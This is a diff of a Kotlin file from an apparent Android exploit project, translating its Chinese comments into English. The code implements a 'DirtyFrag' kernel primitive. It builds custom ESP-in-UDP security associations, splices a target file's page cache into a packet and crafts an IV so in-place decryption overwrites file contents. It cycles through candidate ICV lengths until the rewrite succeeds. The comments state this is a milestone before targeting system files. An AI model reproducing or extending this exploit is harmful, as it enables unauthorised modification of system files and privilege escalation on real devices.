@@ -6,55 +6,57 @@ import java.io.File
 import java.security.SecureRandom
 
 /**
- * DirtyFrag 引擎（native 实现）—— 实现阶梯第 3 步：块改写。
+ * DirtyFrag engine (native implementation)—implementation stage 3: block rewrite.
  *
- * ## 与原 Kotlin 路线的关系
+ * ## Relationship to the original Kotlin approach
  *
- * 早先的版本用 Android 的 `IpSecManager` 建 SA、手工拼包发送，结论是**此路不通**：
- * `IpSecManager` 把 SPI / `alg_trunc_len` / 封装端口全部托管且不可回读，
- * 实测只会得到 `XfrmInNoStates`（按 SPI 查不到 SA）与
- * `XfrmInStateProtoError`（SA 找到但 ICV 对不上）。
- * DirtyFrag 需要的是**自己指定 SA 的每一个字段**，因此改走 native（见 cpp/）。
+ * Earlier versions used Android's `IpSecManager` to create the SA and manually assemble and
+ * send packets. This approach **does not work**: IpSecManager manages the SPI / `alg_trunc_len` /
+ * encapsulation ports and does not expose them for reading. Testing produced only
+ * `XfrmInNoStates` (no SA found for the SPI) and `XfrmInStateProtoError` (SA found but ICV mismatch).
+ * DirtyFrag needs to **specify every SA field itself**, so it now uses native code (see cpp/).
  *
- * ## 报文与 IV
+ * ## Packet and IV
  *
  * ```
- * [ SPI(4) | Seq(4) | IV(16) | 密文(16) | ICV(icv_len) ]
+ * [ SPI(4) | Seq(4) | IV(16) | ciphertext(16) | ICV(icv_len) ]
  * ```
- * 密文就是目标文件的**页缓存本身**（由 `splice` 直接挂进 pipe，不落用户态缓冲）。
- * ESP 的 CBC 解密是 `plaintext = AES_DEC(key, C_old) XOR IV`，所以反推
- * `IV = AES_DEC(key, C_old) XOR C_new`，解密结果即为我们想写入的内容。
+ * The ciphertext is the target file's **page cache itself** (attached directly to a pipe by
+ * `splice`, without a userspace buffer). ESP CBC decryption is
+ * `plaintext = AES_DEC(key, C_old) XOR IV`, so derive
+ * `IV = AES_DEC(key, C_old) XOR C_new`; the decrypted result is the content to write.
  *
- * ## 为什么必须自校准 ICV 长度
+ * ## Why ICV length must be calibrated
  *
- * `crypto_authenc_decrypt()` 先验 ICV 再解密，HMAC 输入长度
- * = `assoclen + cryptlen - authsize` = `skb->len - authsize`。对本报文布局
- * `skb->len = 40 + A`，所以 **HMAC 输入恒为 ESP头(8)+IV(16)+密文(16)=40 字节**，
- * 与 authsize 无关；唯一决定成败的是**随包附加的 ICV 字节数 A 必须等于
- * 内核 SA 的实际 authsize**。而 `alg_trunc_len` 是否真落到内核、xfrm 默认截断
- * 多少，跟设备/内核版本有关，不能靠猜 —— 只能逐个候选实测。
+ * `crypto_authenc_decrypt()` verifies the ICV before decryption. HMAC input length is
+ * `assoclen + cryptlen - authsize` = `skb->len - authsize`. For this packet layout,
+ * `skb->len = 40 + A`, so **the HMAC input is always ESP header (8) + IV (16) + ciphertext
+ * (16) = 40 bytes**, regardless of authsize. Success depends only on **the number of ICV bytes
+ * A appended to the packet matching the SA's actual kernel authsize**. Whether `alg_trunc_len`
+ * reaches the kernel and the default xfrm truncation depend on the device/kernel version,
+ * so they cannot be guessed and each candidate must be tested.
  *
- * 候选不中时内核只会静默丢弃（`XfrmInStateProtoError` +1），
- * 对系统没有任何副作用。
+ * If no candidate matches, the kernel silently drops the packet (`XfrmInStateProtoError` +1),
+ * with no other system side effects.
  */
 object NativeDirtyFrag {
 
     private const val TAG = "NativeDirtyFrag"
 
-    /** ESP-in-UDP 的标准端口（RFC 3948 NAT-T）。 */
+    /** Standard ESP-in-UDP port (RFC 3948 NAT-T). */
     private const val ENC_PORT = 4500
 
-    /** 发送方端口，需与 SA 的封装端口错开以便内核区分方向。 */
+    /** Sender port, kept distinct from the SA encapsulation port so the kernel can distinguish directions. */
     private const val SENDER_PORT = 4501
 
-    /** 测试用 SPI 基址，每次尝试递增避免与残留 SA 冲突。 */
+    /** Test SPI base; increment on each attempt to avoid conflicts with a leftover SA. */
     private const val SPI_BASE = 0x44460000
 
-    /** ICV 长度候选（字节）与说明，顺序即尝试顺序。 */
+    /** Candidate ICV lengths (bytes) and descriptions; this is also the attempt order. */
     private val ICV_CANDIDATES = listOf(
-        16 to "默认截断 128bit（最常见）",
-        32 to "未截断 HMAC-SHA256 全 32 字节",
-        0 to "完全不附加 ICV",
+        16 to "Default 128-bit truncation (most common)",
+        32 to "Untruncated HMAC-SHA256, all 32 bytes",
+        0 to "No ICV appended",
         12 to "96bit",
         20 to "160bit",
         24 to "192bit",
@@ -64,16 +66,18 @@ object NativeDirtyFrag {
         val ok: Boolean,
         val detail: String,
         val log: List<String>,
-        /** 校准命中的 ICV 长度；未命中为 -1。 */
+        /** Calibrated ICV length; -1 if no candidate matched. */
         val icvLen: Int = -1,
     )
 
     /**
-     * 验证原语：对一个**自己可读写**的测试文件做一次真实的 16 字节块改写。
+     * Verify the primitive by performing an actual 16-byte block rewrite on a test file
+     * that is **readable and writable by this app**.
      *
-     * 这是实现阶梯里的分水岭 —— 它之前全是 app 权限内、失败不伤系统的操作；
-     * 它一旦通过，说明「页缓存页确实进了 skb 且被就地解密改写」，
-     * 后续才能去动系统文件。
+     * This is the implementation milestone: before this, all operations run with app
+     * permissions and cannot harm the system if they fail. Passing proves that "a page-cache
+     * page really entered the skb and was rewritten by in-place decryption"; only then can
+     * system files be targeted.
      */
     fun verifyPrimitive(context: Context): Result {
         val log = ArrayList<String>()
@@ -83,7 +87,7 @@ object NativeDirtyFrag {
         }
 
         DirtyFragNative.probe()?.let { why ->
-            return Result(false, "native 调用不可用：$why", log)
+            return Result(false, "Native call unavailable: $why", log)
         }
 
         val probe = File(context.filesDir, "dfr-probe.bin")
@@ -94,43 +98,43 @@ object NativeDirtyFrag {
         var encapFd = -1
         var sendFd = -1
         try {
-            // 1) 造一个 64 字节的测试文件（内容固定，便于人眼核对）。
+            // 1) Create a 64-byte test file with fixed content for easy visual inspection.
             val orig = ByteArray(64) { (0xA0 + it).toByte() }
             probe.outputStream().use { it.write(orig) }
-            step("1. 测试文件已就绪：${probe.absolutePath}（${orig.size} B）")
+            step("1. Test file ready: ${probe.absolutePath} (${orig.size} B)")
 
-            // 2) 接收端：绑定 ENC_PORT 并声明 UDP_ENCAP=ESPINUDP。
+            // 2) Receiver: bind to ENC_PORT and declare UDP_ENCAP=ESPINUDP.
             encapFd = DirtyFragNative.nativeOpenEncapSocket(ENC_PORT)
             if (encapFd < 0) {
-                return Result(false, "开封装 socket 失败 ${DirtyFragNative.describe(encapFd)}", log)
+                return Result(false, "Failed to open encapsulation socket ${DirtyFragNative.describe(encapFd)}", log)
             }
-            step("2. 封装 socket 已就绪：fd=$encapFd port=$ENC_PORT")
+            step("2. Encapsulation socket ready: fd=$encapFd port=$ENC_PORT")
 
-            // 3) 发送端：绑定 SENDER_PORT 并 connect 到 ENC_PORT。
+            // 3) Sender: bind to SENDER_PORT and connect to ENC_PORT.
             sendFd = DirtyFragNative.nativeOpenSenderSocket(SENDER_PORT, ENC_PORT)
             if (sendFd < 0) {
-                return Result(false, "开发送 socket 失败 ${DirtyFragNative.describe(sendFd)}", log)
+                return Result(false, "Failed to open send socket ${DirtyFragNative.describe(sendFd)}", log)
             }
-            step("3. 发送 socket 已就绪：fd=$sendFd $SENDER_PORT → $ENC_PORT")
+            step("3. Send socket ready: fd=$sendFd $SENDER_PORT -> $ENC_PORT")
 
-            // 4) 逐个 ICV 长度候选：建 SA → 改写 → 读回比对。
+            // 4) Try each ICV length candidate: create SA -> rewrite -> read back and compare.
             var spi = SPI_BASE
             var seq = 1
             for ((icvLen, why) in ICV_CANDIDATES) {
                 val initRc = DirtyFragNative.nativeInit(aesKey, authKey, icvLen * 8)
                 if (initRc != 0) {
-                    step("  ICV=$icvLen 初始化失败 ${DirtyFragNative.describe(initRc)}")
+                    step("  ICV=$icvLen initialization failed ${DirtyFragNative.describe(initRc)}")
                     continue
                 }
 
                 spi += 1
                 val saRc = DirtyFragNative.nativeSaAdd(spi, ENC_PORT)
                 if (saRc != 0) {
-                    step("  ICV=$icvLen 建 SA 失败 ${DirtyFragNative.describe(saRc)}")
+                    step("  ICV=$icvLen failed to create SA ${DirtyFragNative.describe(saRc)}")
                     continue
                 }
 
-                // 每次复位文件内容，保证 native 侧读到的 C_old 就是 orig。
+                // Reset the file content each time so native code reads orig as C_old.
                 probe.outputStream().use { it.write(orig) }
                 val desired = ByteArray(16) { (0xC0 + icvLen).toByte() }
 
@@ -143,28 +147,28 @@ object NativeDirtyFrag {
 
                 when {
                     wrc != 0 ->
-                        step("  ICV=$icvLen（$why）: 发包失败 ${DirtyFragNative.describe(wrc)}")
+                        step("  ICV=$icvLen ($why): failed to send packet ${DirtyFragNative.describe(wrc)}")
                     back.contentEquals(desired) -> {
-                        step("  ICV=$icvLen（$why）: ✔ 命中 —— 测试文件已被改写")
-                        step("★ 原语可用：页缓存确实进了 skb 并被就地解密")
+                        step("  ICV=$icvLen ($why): ✔ Match—the test file was rewritten")
+                        step("★ Primitive works: page cache entered the skb and was decrypted in place")
                         DirtyFragNative.nativeSaDel(spi)
-                        return Result(true, "块改写成功（ICV=$icvLen 字节）", log, icvLen)
+                        return Result(true, "Block rewrite succeeded (ICV=$icvLen bytes)", log, icvLen)
                     }
                     back.contentEquals(orig) ->
-                        step("  ICV=$icvLen（$why）: 未命中（包被内核丢弃，文件未变）")
+                        step("  ICV=$icvLen ($why): no match (packet dropped by kernel; file unchanged)")
                     else ->
                         step(
-                            "  ICV=$icvLen（$why）: 文件变了但内容不符 -> " +
+                            "  ICV=$icvLen ($why): file changed but content did not match -> " +
                                 back.take(4).joinToString("") { "%02x".format(it) }
                         )
                 }
                 DirtyFragNative.nativeSaDel(spi)
             }
 
-            step("✗ 所有 ICV 候选均未命中：该内核对 DirtyFrag 原语不可达")
-            return Result(false, "原语不可达（全部 ICV 候选未命中）", log)
+            step("✗ No ICV candidate matched: the DirtyFrag primitive is unreachable on this kernel")
+            return Result(false, "Primitive unreachable (no ICV candidate matched)", log)
         } catch (t: Throwable) {
-            step("✗ 异常：${t.javaClass.simpleName}: ${t.message}")
+            step("✗ Error: ${t.javaClass.simpleName}: ${t.message}")
             return Result(false, "${t.javaClass.simpleName}: ${t.message}", log)
         } finally {
             runCatching { if (encapFd >= 0) DirtyFragNative.nativeClose(encapFd) }
